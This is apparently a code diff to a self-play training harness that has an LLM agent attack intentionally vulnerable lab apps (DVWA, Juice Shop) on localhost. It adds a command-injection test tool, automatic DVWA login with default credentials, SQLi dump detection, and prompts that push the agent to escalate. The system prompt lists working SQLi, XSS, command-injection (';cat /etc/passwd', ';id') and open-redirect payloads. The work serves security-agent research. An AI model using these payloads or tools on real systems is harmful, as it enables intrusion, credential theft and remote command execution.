@@ -24,23 +24,65 @@ UA = "Mozilla/5.0 (SecurityResearch; authorized-lab-test)"
 MAX_STEPS = 12
 TIMEOUT = 15
 
+# Target KAYA-BUG (dibobot banyak biar flag-true naik). DVWA = bug beragam & reliable
+# (sqli/xss/cmd-inj), juice-shop = auth-bypass + mass-assignment. Endpoint mati dibuang.
+DVWA = "http://localhost:8080"
 TARGETS = [
-    "http://localhost:3000/",
-    "http://localhost:3000/rest/products/search?q=apple",
-    "http://localhost:3000/api/Products",
+    # --- DVWA (butuh cookie session low; harness auto-login) ---
+    DVWA + "/vulnerabilities/sqli/?id=1&Submit=Submit",      # SQLi (error-sig + union)
+    DVWA + "/vulnerabilities/sqli_blind/?id=1&Submit=Submit",# SQLi blind (time-based)
+    DVWA + "/vulnerabilities/xss_r/?name=hello",             # reflected XSS
+    DVWA + "/vulnerabilities/xss_s/",                         # stored XSS (form)
+    DVWA + "/vulnerabilities/exec/",                          # command injection (form ip=)
+    # --- Juice Shop (auth-bypass + mass-assignment reliable) ---
+    "http://localhost:3000/rest/user/login",                 # SQLi auth-bypass (test_login)
+    "http://localhost:3000/api/Users",                        # mass-assignment register (role=admin)
+    # --- sedikit endpoint "aman" biar model latihan juga conclude not_confirmed jujur ---
     "http://localhost:3000/api/Products/1",
     "http://localhost:3000/api/Feedbacks",
-    "http://localhost:3000/api/Users/1",
-    "http://localhost:3000/api/BasketItems/1",
-    "http://localhost:3000/rest/user/login",
-    "http://localhost:3000/api/Users",
-    "http://localhost:3000/#/search",
-    "https://ginandjuice.shop/catalog",
-    "https://juice-shop.herokuapp.com/rest/products/search?q=apple",
 ]
+# bobot: target kaya-bug diulang biar proporsi episode "ada peluang flag" tinggi
+TARGET_WEIGHTS = {
+    DVWA + "/vulnerabilities/sqli/?id=1&Submit=Submit": 3,
+    DVWA + "/vulnerabilities/sqli_blind/?id=1&Submit=Submit": 2,
+    DVWA + "/vulnerabilities/xss_r/?name=hello": 3,
+    DVWA + "/vulnerabilities/xss_s/": 1,
+    DVWA + "/vulnerabilities/exec/": 3,
+    "http://localhost:3000/rest/user/login": 3,
+    "http://localhost:3000/api/Users": 3,
+    "http://localhost:3000/api/Products/1": 1,
+    "http://localhost:3000/api/Feedbacks": 1,
+}
+WEIGHTED_TARGETS = []
+for _t in TARGETS:
+    WEIGHTED_TARGETS.extend([_t] * TARGET_WEIGHTS.get(_t, 1))
 
 SESSION = requests.Session()
 SESSION.headers.update({"User-Agent": UA})
+
+_DVWA_READY = [False]
+def _dvwa_login():
+    """Login DVWA admin/password + set security=low, taruh cookie di SESSION global.
+    Dipanggil sekali di awal; semua request DVWA otomatis bawa PHPSESSID + security=low."""
+    import threading as _th
+    if _DVWA_READY[0]:
+        return
+    with _th.Lock():
+        if _DVWA_READY[0]:
+            return
+        try:
+            def _tok(path):
+                rr = SESSION.get(DVWA + path, timeout=TIMEOUT)
+                mm = re.search(r"name=['\"]user_token['\"]\s+value=['\"]([0-9a-f]+)['\"]", rr.text)
+                return mm.group(1) if mm else ""
+            SESSION.post(DVWA + "/setup.php", data={"create_db": "Create / Reset Database", "user_token": _tok("/setup.php")}, timeout=30)
+            SESSION.post(DVWA + "/login.php", data={"username": "admin", "password": "password", "Login": "Login", "user_token": _tok("/login.php")}, timeout=TIMEOUT)
+            SESSION.post(DVWA + "/security.php", data={"security": "low", "seclev_submit": "Submit", "user_token": _tok("/security.php")}, timeout=TIMEOUT)
+            # security=low juga via cookie (beberapa halaman baca cookie)
+            SESSION.cookies.set("security", "low")
+            _DVWA_READY[0] = True
+        except Exception:
+            pass
 
 def fix_url(u):
     if not isinstance(u, str): return u
@@ -52,6 +94,8 @@ def fix_url(u):
 def _get(url, **kw):
     kw.setdefault("timeout", TIMEOUT)
     kw.setdefault("allow_redirects", kw.pop("follow", True))
+    if isinstance(url, str) and (":8080" in url or "/vulnerabilities/" in url):
+        _dvwa_login()
     return SESSION.get(url, **kw)
 
 def tool_get_headers(args):
@@ -114,6 +158,11 @@ def tool_test_param(args):
         # SQLi: signature error SQL eksplisit ATAU anomali timing (blind sleep-based)
         sql_err = bool(re.search(r"SQL syntax|mysql_fetch|ORA-\d+|SQLite|PostgreSQL.*ERROR|Unclosed quotation|Warning.*mysqli|SQLSTATE|SqlException|syntax error at or near|quoted string not properly terminated", body, re.I))
         sql_time_blind = bool(re.search(r"sleep\s*\(\s*\d|pg_sleep|waitfor\s+delay|benchmark\s*\(", payload, re.I) and elapsed >= 4.0)
+        # SQLi DUMP (UNION/boolean sukses): payload berisi OR/UNION + response bocorin banyak baris data
+        # (DVWA: "First name:" / "Surname:" berulang; atau >1 record muncul dari injeksi tautologi)
+        is_sqli_payload = bool(re.search(r"'\s*or\s*'?1'?\s*=\s*'?1|union\s+select|or\s+1=1", payload, re.I))
+        dump_markers = len(re.findall(r"First name:|Surname:|admin|password", body, re.I))
+        sqli_dump = bool(is_sqli_payload and dump_markers >= 4 and r.status_code == 200)
         # Open-redirect: Location header ngarah ke HOST LUAR yang disebut di payload
         loc = r.headers.get("Location", "") if (r.is_redirect or r.status_code in (301,302,303,307,308)) else ""
         open_redirect = False
@@ -130,6 +179,7 @@ def tool_test_param(args):
                            "payload_reflected_raw": reflected, "payload_reflected_escaped_only": bool(reflected_escaped and not reflected),
                            "xss_unescaped_confirmed": xss_unescaped,
                            "sql_error_signature": sql_err, "sql_time_blind_confirmed": sql_time_blind,
+                           "sqli_dump_confirmed": sqli_dump,
                            "redirect_location": loc or None, "open_redirect_confirmed": open_redirect,
                            "body_len": len(body), "snippet_around_payload": snippet})
     except Exception as e:
@@ -270,6 +320,46 @@ def tool_test_mass_assignment(args):
     except Exception as e:
         return "ERROR: %s" % e
 
+def tool_test_cmd_inject(args):
+    """Command injection: kirim payload shell (;id, |id, `id`, $(id)) ke param/form,
+    cek output perintah OS (uid=.. gid=..) muncul di response -> RCE/command-inj FATAL.
+    args: url, param (default 'ip'), payload (default '127.0.0.1;id'), method(GET/POST), extra(dict form lain)."""
+    url = fix_url(args.get("url"))
+    if not url:
+        return "ERROR: need url"
+    param = args.get("param", "ip")
+    payload = args.get("payload", "127.0.0.1;id")
+    method = (args.get("method") or "POST").upper()
+    extra = args.get("extra") or {}
+    try:
+        # DVWA exec butuh user_token dari form -> ambil dulu
+        tok = ""
+        if "dvwa" in url.lower() or ":8080" in url or "/vulnerabilities/" in url:
+            _dvwa_login()
+            rr = SESSION.get(url, timeout=TIMEOUT)
+            mm = re.search(r"name=['\"]user_token['\"]\s+value=['\"]([0-9a-f]+)['\"]", rr.text)
+            tok = mm.group(1) if mm else ""
+        data = {param: payload, "Submit": "Submit"}
+        if tok:
+            data["user_token"] = tok
+        data.update(extra)
+        if method == "GET":
+            r = _get(url, params=data, follow=False)
+        else:
+            r = SESSION.post(url, data=data, timeout=TIMEOUT, allow_redirects=False)
+        body = r.text
+        # bukti RCE: output `id` (uid= gid=), `whoami`, atau isi /etc/passwd (root:x:)
+        cmd_out = bool(re.search(r"uid=\d+\([^)]*\)\s+gid=\d+", body) or
+                       re.search(r"root:.*:0:0:", body) or
+                       re.search(r"\b(Linux|Darwin)\b.*\b\d+\.\d+", body))
+        m = re.search(r"(uid=\d+\([^)]*\)\s+gid=\d+[^\n<]*)", body)
+        proof = m.group(1)[:120] if m else None
+        return json.dumps({"url": url, "param": param, "status": r.status_code, "payload": payload[:60],
+                           "cmd_injection_confirmed": cmd_out, "proof": proof,
+                           "note": "OS command output in response -> remote command execution (FATAL)" if cmd_out else "no command output"})
+    except Exception as e:
+        return "ERROR: %s" % e
+
 def tool_run_code(args):
     import subprocess as _sp
     code = args.get("code", "")
@@ -292,6 +382,7 @@ TOOLS = {"get_headers": tool_get_headers, "get_body_summary": tool_get_body_summ
          "probe_path": tool_probe_path, "test_param": tool_test_param,
          "test_login": tool_test_login, "test_cookie_jwt": tool_test_cookie_jwt,
          "test_idor": tool_test_idor, "test_mass_assignment": tool_test_mass_assignment,
+         "test_cmd_inject": tool_test_cmd_inject,
          "run_code": tool_run_code}
 
 SYSTEM = (
@@ -311,18 +402,20 @@ SYSTEM = (
     '- test_cookie_jwt {"url":"<login endpoint>"} or {"token":"<jwt>"}  -> inspect the session token; returns jwt_weak_confirmed=true if alg=none (forgeable) and flags role/balance claims that enable privilege or balance manipulation.\n'
     '- test_idor {"url":"<obj url ending in an id>","id_values":[1,2,3]}  -> fetch several object ids without auth; returns idor_confirmed=true if multiple distinct objects are readable (broken access / read other users data).\n'
     '- test_mass_assignment {"url":"<register/update endpoint>","evil_field":"role","evil_value":"admin"}  -> send a forbidden field; returns mass_assignment_confirmed=true if the server accepts it (privilege escalation / balance tamper).\n'
+    '- test_cmd_inject {"url":"<exec/ping endpoint>","param":"ip","payload":"127.0.0.1;id"}  -> inject an OS command; returns cmd_injection_confirmed=true if command output (uid=.. gid=..) appears (RCE, FATAL).\n'
     '- run_code {"code":"<python>"}  -> WRITE YOUR OWN tool. Runs your Python in a sandbox (requests available; lab hosts only, no file write, no shell, ~18s). print() findings.\n\n'
     "PAYLOAD ARSENAL (these are proven building blocks — PICK and ADAPT to the target param/context, do not fire blindly; always read the test_param flags afterwards):\n"
-    "- SQLi: '  |  ' OR 1=1--  |  ' OR SLEEP(5)--  |  ')) OR SLEEP(5)-- -  |  apple')) UNION SELECT sql,2 FROM sqlite_master--  |  1' AND '1'='1\n"
+    "- SQLi: '  |  ' OR '1'='1  |  ' OR 1=1--  |  ' OR SLEEP(5)--  |  ')) OR SLEEP(5)-- -  |  1' UNION SELECT user,password FROM users--  |  1' AND '1'='1\n"
     "- XSS: '  |  \"><script>alert(1)</script>  |  <img src=x onerror=alert(1)>  |  \"><svg onload=alert(1)>  |  javascript:alert(1)\n"
+    "- Command injection (test_cmd_inject, FATAL RCE): 127.0.0.1;id  |  127.0.0.1|id  |  ;cat /etc/passwd  |  `id`  |  $(id)  |  127.0.0.1 && whoami\n"
     "- Open-redirect: //evil.example/  |  https://evil.example/  |  /\\evil.example  |  https:evil.example\n"
     "- Auth bypass (test_login, FATAL): email=' OR 1=1--  |  admin' OR '1'='1  |  admin'--  |  ' OR 1=1 LIMIT 1--  -> logs in as first/admin user without a password.\n"
     "- Cookie/JWT (test_cookie_jwt, FATAL): check alg=none (forge any user/role), or a role/balance claim in the token you could tamper to escalate privilege or inflate balance/saldo.\n"
-    "Strategy: start with a single quote ' to see if input is unsanitised, then escalate to a class-specific payload. For login forms, try SQLi auth-bypass with test_login. After any login, inspect the token with test_cookie_jwt. If one vector fails, SWITCH class or param instead of repeating.\n\n"
+    "Strategy: start with a single quote ' to see if input is unsanitised, then ESCALATE to a class-specific payload (do NOT stop at ' alone — a single quote rarely trips a flag; you must try the real exploit payload). For an 'id'/'q'/search param try SQLi ' OR '1'='1 and the UNION/SLEEP forms. For a 'name'/search reflected into HTML try the <script>/onerror XSS payloads. For a ping/exec/ip param try test_cmd_inject with ;id. For login forms, try SQLi auth-bypass with test_login. If one vector fails, SWITCH class or param instead of repeating.\n\n"
     "HARD RULES:\n"
     "- NEVER claim a result from a tool you did not call. Only state what the tool output actually shows.\n"
     '- The "verdict" field MUST be EXACTLY one of two strings: "vulnerable" or "not_confirmed". NEVER put a flag name (like "xss_unescaped_confirmed" or "open_redirect_confirmed") as the verdict, and NEVER combine with "|". Flag names go in "vuln_class", not "verdict".\n'
-    '- verdict="vulnerable" is ALLOWED ONLY IF a tool output literally contains one of these with value true: xss_unescaped_confirmed, sql_error_signature, sql_time_blind_confirmed, open_redirect_confirmed, auth_bypass_confirmed, jwt_weak_confirmed, idor_confirmed, mass_assignment_confirmed. A plain HTTP 200/500, a status code, a reflection, or "STDOUT: ..." is NOT proof. No such true flag -> verdict MUST be "not_confirmed".\n'
+    '- verdict="vulnerable" is ALLOWED ONLY IF a tool output literally contains one of these with value true: xss_unescaped_confirmed, sql_error_signature, sql_time_blind_confirmed, sqli_dump_confirmed, open_redirect_confirmed, auth_bypass_confirmed, jwt_weak_confirmed, idor_confirmed, mass_assignment_confirmed, cmd_injection_confirmed. A plain HTTP 200/500, a status code, a reflection, or "STDOUT: ..." is NOT proof. No such true flag -> verdict MUST be "not_confirmed".\n'
     '- READ YOUR OWN TOOL OUTPUT: if a *_confirmed/sql_error_signature flag shows true, you MUST conclude verdict="vulnerable" and quote that exact line in "evidence". Do NOT say not_confirmed when a flag already proved it.\n'
     "- A confirmed flag is PERMANENT: once ANY earlier tool output in this session showed a true flag, the target IS vulnerable. Do NOT downgrade to not_confirmed just because a LATER probe returned false. Conclude vulnerable and cite the earlier true-flag line.\n"
     '- The "evidence" field must be the EXACT tool line that contains the true flag (copy it). If you cannot copy such a line, you do not have a bug -> not_confirmed.\n'
@@ -351,7 +444,8 @@ def vllm_chat(messages, max_tokens=420, temperature=0.7):
 
 _HARD_FLAGS = ("xss_unescaped_confirmed", "sql_error_signature", "sql_time_blind_confirmed",
                "open_redirect_confirmed", "auth_bypass_confirmed", "jwt_weak_confirmed",
-               "idor_confirmed", "mass_assignment_confirmed")
+               "idor_confirmed", "mass_assignment_confirmed", "cmd_injection_confirmed",
+               "sqli_dump_confirmed")
 
 def _history_has_flag(history):
     for h in history:
@@ -361,10 +455,56 @@ def _history_has_flag(history):
                 return True
     return False
 
+_SHARP_TOOLS = ("test_login", "test_cmd_inject", "test_mass_assignment", "test_idor", "test_cookie_jwt")
+def _tried_sharp_vector(history):
+    """Sudahkah model coba vektor EXPLOIT sungguhan (bukan cuma probe/headers/body/quote polos)?
+    Agresif: dorong coba vektor tajam dulu sebelum nyerah, TAPI verdict-gate tetap jaga FP 0%."""
+    for h in history:
+        t = h.get("tool")
+        if t in _SHARP_TOOLS:
+            return True
+        if t == "test_param":
+            pl = str((h.get("args") or {}).get("payload", ""))
+            # payload exploit nyata (bukan cuma ' polos): ada OR/UNION/SLEEP/script/onerror/;id
+            if re.search(r"\bor\b|union|sleep|select|<script|onerror|onload|;\s*id|\|\s*id|/etc/passwd|//", pl, re.I):
+                return True
+    return False
+
+def _suggest_vector(target, history):
+    """Saran vektor tajam yang RELEVAN dengan target & belum dicoba (buat nudge persistence)."""
+    low = (target or "").lower()
+    tried = {h.get("tool") for h in history}
+    if "login" in low and "test_login" not in tried:
+        return 'This is a LOGIN endpoint. Try test_login {"url":"%s","email":"\' OR 1=1--","password":"x"} for an auth-bypass before giving up.' % target
+    if ("/exec" in low or "ip" in low) and "test_cmd_inject" not in tried:
+        return 'This is a command/exec endpoint. Try test_cmd_inject {"url":"%s","param":"ip","payload":"127.0.0.1;id"} before giving up.' % target
+    if ("/users" in low or "register" in low) and "test_mass_assignment" not in tried:
+        return 'This is a register/user endpoint. Try test_mass_assignment {"url":"%s","evil_field":"role","evil_value":"admin"} before giving up.' % target
+    if ("sqli" in low or "id=" in low or "?q=" in low or "search" in low):
+        return 'There is an injectable parameter here. Use test_param with a REAL SQLi exploit payload like "\' OR \'1\'=\'1" or "1\' UNION SELECT user,password FROM users--" (not just a bare quote) and read sqli_dump_confirmed / sql_error_signature.'
+    if ("xss" in low or "name=" in low):
+        return 'There is a reflected parameter here. Use test_param with an HTML-breaking XSS payload like "<script>alert(1)</script>" or "<img src=x onerror=alert(1)>" and read xss_unescaped_confirmed.'
+    return 'You have not tried a real exploit payload yet. Pick a class-specific payload from the arsenal (not just a bare quote) and run a test_* tool before concluding.'
+
+def _start_hint(target):
+    """Arahkan langsung ke vektor yang tepat biar model nggak buang step probe_path dulu."""
+    low = (target or "").lower()
+    if "login" in low:
+        return " This is a LOGIN endpoint — go straight for an auth-bypass with test_login (email=\"' OR 1=1--\"). Do NOT probe paths."
+    if "/exec" in low:
+        return " This is a command-exec endpoint — go straight for test_cmd_inject (param=\"ip\", payload=\"127.0.0.1;id\"). Do NOT probe paths."
+    if "/users" in low or "register" in low:
+        return " This is a user/register endpoint — go straight for test_mass_assignment (evil_field=\"role\", evil_value=\"admin\"). Do NOT probe paths."
+    if "id=" in low or "sqli" in low:
+        return " There is an injectable 'id' parameter — go straight for test_param with a SQLi payload (\"' OR '1'='1\" or a UNION payload). Do NOT probe paths."
+    if "name=" in low or "xss" in low:
+        return " There is a reflected 'name' parameter — go straight for test_param with an XSS payload (\"<script>alert(1)</script>\"). Do NOT probe paths."
+    return " Inspect with get_body_summary first to find a parameter, then test it. Avoid guessing paths."
+
 def run_episode(target, ep_id):
     messages = [{"role": "system", "content": SYSTEM},
-                {"role": "user", "content": "Authorized lab target URL: %s\nBegin. One JSON object." % target}]
-    history = []; attempts = []; seen_calls = {}; forced = False
+                {"role": "user", "content": "Authorized lab target URL: %s\nBegin. One JSON object.%s" % (target, _start_hint(target))}]
+    history = []; attempts = []; seen_calls = {}; forced = False; pushed = [False]
 
     def force_conclude(tag):
         messages.append({"role": "user", "content": "Stop. Based ONLY on the tool outputs above, respond now with EXACTLY {\"done\":true,\"verdict\":\"vulnerable|not_confirmed\",\"vuln_class\":...,\"evidence\":<exact tool output string you actually saw>,\"analysis\":...}. Do not invent results. If no tool output proves a bug, verdict is 'not_confirmed'."})
@@ -404,13 +544,26 @@ def run_episode(target, ep_id):
                     "An HTTP 200/500, a status code, or a reflection is NOT proof. Either run a test_* tool that returns a true flag now, "
                     "or conclude verdict=\"not_confirmed\". Respond with ONE JSON object."})
                 continue
+            # NUDGE PERSISTENCE (agresif): mau nyerah not_confirmed, tapi belum ada flag true DAN
+            # belum coba vektor exploit tajam yang relevan -> dorong SEKALI coba dulu (anti nyerah dini).
+            # Verdict-gate di atas tetap jaga FP: model TIDAK bisa klaim vulnerable tanpa flag true.
+            if (obj.get("verdict") == "not_confirmed" and not pushed[0]
+                    and not _history_has_flag(history) and not _tried_sharp_vector(history)
+                    and step < MAX_STEPS - 1):
+                pushed[0] = True
+                messages.append({"role": "assistant", "content": json.dumps(obj)})
+                messages.append({"role": "user", "content":
+                    "[PUSH] Do not give up yet — you have NOT tried a real exploit payload. "
+                    + _suggest_vector(target, history) +
+                    " Run ONE more real test now. If it still returns no true flag, THEN conclude not_confirmed. One JSON object."})
+                continue
             history.append({"step": step, "model": obj, "final": True}); break
         tname = obj.get("tool"); targs = obj.get("args", {}) or {}
         sig = tname + "|" + json.dumps(targs, sort_keys=True)
         seen_calls[sig] = seen_calls.get(sig, 0) + 1
         repeated = seen_calls[sig] >= 2
         # loop-guard lebih ketat: probe_path diulang banyak (beda path pun) -> dorong ganti tool
-        probe_spam = tname == "probe_path" and sum(1 for k in seen_calls if k.startswith("probe_path|")) >= 3
+        probe_spam = tname == "probe_path" and sum(1 for k in seen_calls if k.startswith("probe_path|")) >= 2
         stuck = sum(1 for v in seen_calls.values() if v >= 2)
         if tname == "probe_path" and "base" not in targs: targs["base"] = target
         if repeated:
@@ -432,7 +585,7 @@ def run_episode(target, ep_id):
                       "A confirmed flag stays valid even if later tests return false." % _ff)
         if repeated: nudge += "\n\n[GUARD] That exact call was REFUSED (duplicate). Change approach completely or conclude."
         if stuck >= 3: nudge += "\n\n[GUARD] You are stuck repeating vectors. CONCLUDE NOW based on evidence so far."
-        if "ERROR: unknown tool" in result: nudge += "\n\n[GUARD] That tool does not exist. Use ONLY: get_headers, get_body_summary, probe_path, test_param, run_code."
+        if "ERROR: unknown tool" in result: nudge += "\n\n[GUARD] That tool does not exist. Use ONLY: get_headers, get_body_summary, probe_path, test_param, test_login, test_cookie_jwt, test_idor, test_mass_assignment, test_cmd_inject, run_code."
         if step >= MAX_STEPS - 1: nudge += "\n\n[GUARD] Almost out of steps. CONCLUDE NOW."
         elif len(attempts) >= 3: nudge += "\n\n[attempts:\n" + "\n".join("- " + a for a in attempts[-5:]) + "\nSwitch vuln class, try run_code, or conclude.]"
         messages.append({"role": "user", "content": "TOOL RESULT:\n%s%s\n\nNext JSON object." % (result[:1500], nudge)})
@@ -456,12 +609,17 @@ def main():
         except Exception:
             time.sleep(5)
     print("[selfplay-vllm] vLLM ready. episodes=%d concurrency=%d" % (args.episodes, args.concurrency), flush=True)
+    try:
+        _dvwa_login()
+        print("[selfplay-vllm] DVWA session ready=%s" % _DVWA_READY[0], flush=True)
+    except Exception as e:
+        print("[selfplay-vllm] DVWA setup warn: %s" % e, flush=True)
 
     lock = threading.Lock()
     n_done = [0]; n_vuln = [0]
     f = open(args.out, "w", encoding="utf-8")
     def work(ep):
-        target = TARGETS[(ep - 1) % len(TARGETS)]
+        target = WEIGHTED_TARGETS[(ep - 1) % len(WEIGHTED_TARGETS)]
         try:
             rec = run_episode(target, ep)
         except Exception as e:
